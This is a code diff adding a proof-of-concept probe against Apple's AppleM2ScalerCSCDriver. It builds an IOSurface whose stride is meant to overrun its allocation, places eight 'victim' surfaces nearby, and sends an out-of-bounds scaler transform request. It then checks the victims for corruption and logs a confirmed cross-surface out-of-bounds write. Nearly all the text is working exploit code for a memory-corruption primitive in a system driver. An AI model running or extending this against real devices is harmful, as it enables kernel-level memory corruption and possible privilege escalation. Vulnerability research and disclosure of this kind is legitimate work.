@@ -604,6 +604,24 @@ static IOSurfaceRef make_420f_dst(uint32_t w) {
         @"IOSurfacePlaneInfo": @[ p0, p1, p2 ] });
 }
 
+static IOSurfaceRef make_420f_dst_noabsorb(uint32_t w) {
+    // Two-plane destination: chroma (p1) is the last plane, so the stride
+    // overshoot leaves the IOSurface allocation and lands in the next DART page.
+    uint32_t h = 4096;
+    size_t p0sz = (size_t)w * h;
+    size_t p1sz = (size_t)(w / 2) * 2048;
+    NSDictionary *p0 = @{ @"IOSurfacePlaneWidth": @(w), @"IOSurfacePlaneHeight": @(h),
+                          @"IOSurfacePlaneBytesPerRow": @(w), @"IOSurfacePlaneOffset": @0,
+                          @"IOSurfacePlaneSize": @(p0sz) };
+    NSDictionary *p1 = @{ @"IOSurfacePlaneWidth": @(w / 2), @"IOSurfacePlaneHeight": @2048,
+                          @"IOSurfacePlaneBytesPerRow": @(w / 2), @"IOSurfacePlaneOffset": @(p0sz),
+                          @"IOSurfacePlaneSize": @(p1sz) };
+    return gIOSurfaceCreate((__bridge CFDictionaryRef)@{
+        @"IOSurfaceWidth": @(w), @"IOSurfaceHeight": @(h),
+        @"IOSurfacePixelFormat": @(0x34323066),
+        @"IOSurfacePlaneInfo": @[ p0, p1 ] });
+}
+
 static void build_transform_request(uint8_t *q, uint32_t srcID, uint32_t dstID,
                                     int32_t w, int32_t h, int32_t y) {
     memset(q, 0, 0x1b0);
@@ -732,8 +750,133 @@ static int run_direct_probe(void) {
     return 0;
 }
 
+#define VICTIM_COUNT 8
+
+static io_connect_t open_scaler_session(io_service_t *svcOut) {
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                                                   IOServiceMatching("AppleM2ScalerCSCDriver"));
+    log_both("directx: service=0x%x", svc);
+    if (!svc) return 0;
+
+    io_connect_t conn = 0;
+    for (uint32_t t = 0; t <= 3 && !conn; t++) {
+        io_connect_t c = 0;
+        kern_return_t kr = IOServiceOpen(svc, mach_task_self(), t, &c);
+        log_both("directx: IOServiceOpen type=%u kr=0x%x conn=0x%x", t, kr, c);
+        if (kr == KERN_SUCCESS && c) conn = c;
+    }
+    if (!conn) {
+        IOObjectRelease(svc);
+        return 0;
+    }
+
+    struct { uint64_t a, b, c; } in0 = { 2, 0xc350, 0x7a120 };
+    kern_return_t kc = IOConnectCallStructMethod(conn, 0xa, &in0, sizeof(in0), NULL, NULL);
+    log_both("directx: session sel=0xa kr=0x%x", kc);
+    if (kc != KERN_SUCCESS) {
+        IOServiceClose(conn);
+        IOObjectRelease(svc);
+        return 0;
+    }
+    *svcOut = svc;
+    return conn;
+}
+
+static int run_direct_cross(void) {
+    if (!load_iosurface()) return -1;
+    if (!gIOSurfaceGetID || !gIOSurfaceGetAllocSize || !gIOSurfaceGetBaseAddressOfPlane) {
+        log_both("directx: missing IOSurface plane symbols");
+        return -1;
+    }
+
+    io_service_t svc = 0;
+    io_connect_t conn = open_scaler_session(&svc);
+    if (!conn) return -1;
+
+    const uint32_t widths[] = { 1024, 4096 };
+    for (size_t wi = 0; wi < sizeof(widths)/sizeof(widths[0]); wi++) {
+        uint32_t w = widths[wi];
+        IOSurfaceRef src = make_420f_src(w);
+        IOSurfaceRef dst = make_420f_dst_noabsorb(w);
+        if (!src || !dst) {
+            log_both("directx: create fail w=%u src=%p dst=%p", w, src, dst);
+            if (src) CFRelease(src);
+            if (dst) CFRelease(dst);
+            continue;
+        }
+
+        IOSurfaceRef victims[VICTIM_COUNT];
+        memset(victims, 0, sizeof(victims));
+        for (int i = 0; i < VICTIM_COUNT; i++) {
+            victims[i] = make_surface(64, 64, 'BGRA', 0x4000, nil, nil);
+            if (victims[i]) fill_surface_pattern(victims[i], 0xEE, 0x4000);
+        }
+
+        uint8_t *s0 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(src, 0);
+        uint8_t *s1 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(src, 1);
+        uint8_t *s2 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(src, 2);
+        uint8_t *d0 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(dst, 0);
+        uint8_t *d1 = (uint8_t *)gIOSurfaceGetBaseAddressOfPlane(dst, 1);
+        size_t p0sz = (size_t)w * 16;
+        size_t p1sz = (size_t)(w / 2) * 8;
+        size_t p2sz = (size_t)w * 2;
+        size_t dp0sz = (size_t)w * 4096;
+        size_t dp1sz = (size_t)(w / 2) * 2048;
+
+        gIOSurfaceLock(src, 0, NULL);
+        if (s0) { memset(s0, 0x5A, p0sz); for (size_t r = 0; r * w < p0sz; r++) s0[r * w] = (uint8_t)(0xA0 + (r & 0x0f)); }
+        if (s1) memset(s1, 0x5A, p1sz);
+        if (s2) memset(s2, 0x5A, p2sz);
+        gIOSurfaceUnlock(src, 0, NULL);
+
+        gIOSurfaceLock(dst, 0, NULL);
+        if (d0) memset(d0, 0xCC, dp0sz);
+        if (d1) memset(d1, 0xCC, dp1sz);
+        gIOSurfaceUnlock(dst, 0, NULL);
+
+        uint32_t sid = gIOSurfaceGetID(src);
+        uint32_t did = gIOSurfaceGetID(dst);
+        uint8_t q[0x1b0];
+        uint32_t cmd = 0;
+
+        build_transform_request(q, sid, did, (int32_t)w, 16, 0);
+        mark_case("directx", "safe y=0", (int64_t)w, 0, 0, 0);
+        kern_return_t kr = IOConnectCallStructMethod(conn, 1, q, sizeof(q), NULL, NULL);
+        log_case("directx", "safe y=0", (int64_t)w, 0, 0, 0, kr, cmd);
+
+        build_transform_request(q, sid, did, (int32_t)w, 16, 4080);
+        mark_case("directx", "oob y=4080", (int64_t)w, 0, 0, 0);
+        kr = IOConnectCallStructMethod(conn, 1, q, sizeof(q), NULL, NULL);
+        log_case("directx", "oob y=4080", (int64_t)w, 0, 0, 0, kr, cmd);
+
+        int total_dirty = 0;
+        if (kr == KERN_SUCCESS) {
+            for (int i = 0; i < VICTIM_COUNT; i++) {
+                if (!victims[i]) continue;
+                size_t first = 0;
+                int changed = scan_surface_pattern(victims[i], 0xEE, 0x4000, &first);
+                log_both("directx: w=%u victim %d dirty=%d first=0x%zx", w, i, changed, first);
+                total_dirty += changed;
+            }
+        }
+        log_both("directx: w=%u total victim dirty=%d", w, total_dirty);
+        if (total_dirty > 0) {
+            log_both("directx: CROSS-SURFACE OOB WRITE CONFIRMED w=%u", w);
+        }
+
+        for (int i = 0; i < VICTIM_COUNT; i++) if (victims[i]) CFRelease(victims[i]);
+        CFRelease(src);
+        CFRelease(dst);
+    }
+
+    IOServiceClose(conn);
+    IOObjectRelease(svc);
+    return 0;
+}
+
 int run_scaler_probe(int full) {
     if (full == 5) return run_direct_probe();
+    if (full == 6) return run_direct_cross();
 
     BOOL ios_ok = load_iosurface();
     BOOL acc_ok = load_accelerator();
